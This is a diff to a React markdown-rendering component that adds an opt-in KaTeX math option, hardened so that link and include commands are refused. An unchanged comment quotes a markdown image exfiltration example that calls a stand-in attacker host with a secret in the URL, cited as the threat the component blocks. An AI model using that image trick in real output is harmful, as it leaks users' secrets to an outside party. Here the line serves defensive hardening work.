@@ -18,6 +18,11 @@
 //     (anti-exfiltration `![x](https://attaquant.tld/log?secret=…)`) ;
 //     l'image devient un lien explicite à cliquer.
 // Perf (streaming) : plugins = constantes de module, composants mémoïsés.
+//
+// Phase D8 (Q1) : option `math` (remark-math + rehype-katex) réservée à
+// l'aperçu des fichiers du dépôt (CodeViewer). KaTeX `trust: false` →
+// \href, \url, \includegraphics, \htmlClass… refusés ; rehype-katex produit
+// un arbre hast (aucun innerHTML). Le CSS KaTeX est importé par l'appelant.
 // ═══════════════════════════════════════════════════════════════
 
 import { createContext, memo, useContext, useMemo, type ReactNode } from "react";
@@ -25,6 +30,8 @@ import Link from "next/link";
 import ReactMarkdown, { type Components, type Options } from "react-markdown";
 import remarkBreaks from "remark-breaks";
 import remarkGfm from "remark-gfm";
+import remarkMath from "remark-math";
+import rehypeKatex, { type Options as KatexOptions } from "rehype-katex";
 
 // ── URL ──────────────────────────────────────────────────────
 
@@ -64,9 +71,20 @@ export type SafeMarkdownClassNames = Partial<
 >;
 
 type RemarkPlugin = NonNullable<Options["remarkPlugins"]>[number];
+type RehypePlugin = NonNullable<Options["rehypePlugins"]>[number];
 
 /** Plugins de base — constante de module (jamais recréée au rendu). */
 const BASE_PLUGINS: RemarkPlugin[] = [remarkGfm, remarkBreaks];
+/** Plugins de base + formules `$…$` / `$$…$$` (option `math`). */
+const MATH_PLUGINS: RemarkPlugin[] = [...BASE_PLUGINS, remarkMath];
+
+/**
+ * KaTeX durci : aucune commande « de confiance ». Les erreurs de syntaxe sont
+ * gérées par rehype-katex lui-même (rendu `.katex-error`, jamais d'exception).
+ */
+const KATEX_OPTIONS: KatexOptions = { trust: false, strict: "ignore" };
+const MATH_REHYPE: RehypePlugin[] = [[rehypeKatex, KATEX_OPTIONS]];
+const NO_REHYPE: RehypePlugin[] = [];
 
 /** Vrai à l'intérieur d'un `<pre>` → `<code>` de bloc (pas inline). */
 const InPreContext = createContext(false);
@@ -180,6 +198,8 @@ export interface SafeMarkdownProps {
   allowImages?: boolean;
   /** Plugins remark additionnels (ex. mentions) — constante ou mémoïsés. */
   extraRemarkPlugins?: RemarkPlugin[];
+  /** Formules KaTeX `$…$` / `$$…$$` (défaut : non — aperçu de fichiers uniquement). */
+  math?: boolean;
 }
 
 const NO_CLASSES: SafeMarkdownClassNames = {};
@@ -191,17 +211,24 @@ export const SafeMarkdown = memo(function SafeMarkdown({
   classNames = NO_CLASSES,
   allowImages = false,
   extraRemarkPlugins = NO_PLUGINS,
+  math = false,
 }: SafeMarkdownProps) {
   const components = useMemo(() => buildComponents(classNames, allowImages), [classNames, allowImages]);
-  const plugins = useMemo(
-    () => (extraRemarkPlugins.length ? [...BASE_PLUGINS, ...extraRemarkPlugins] : BASE_PLUGINS),
-    [extraRemarkPlugins],
-  );
+  const plugins = useMemo(() => {
+    const base = math ? MATH_PLUGINS : BASE_PLUGINS;
+    return extraRemarkPlugins.length ? [...base, ...extraRemarkPlugins] : base;
+  }, [extraRemarkPlugins, math]);
+  const rehypePlugins = math ? MATH_REHYPE : NO_REHYPE;
 
   if (!text) return null;
   return (
     <div className={cx("shinobi-markdown", className)}>
-      <ReactMarkdown remarkPlugins={plugins} components={components} urlTransform={safeUrlTransform}>
+      <ReactMarkdown
+        remarkPlugins={plugins}
+        rehypePlugins={rehypePlugins}
+        components={components}
+        urlTransform={safeUrlTransform}
+      >
         {text}
       </ReactMarkdown>
     </div>
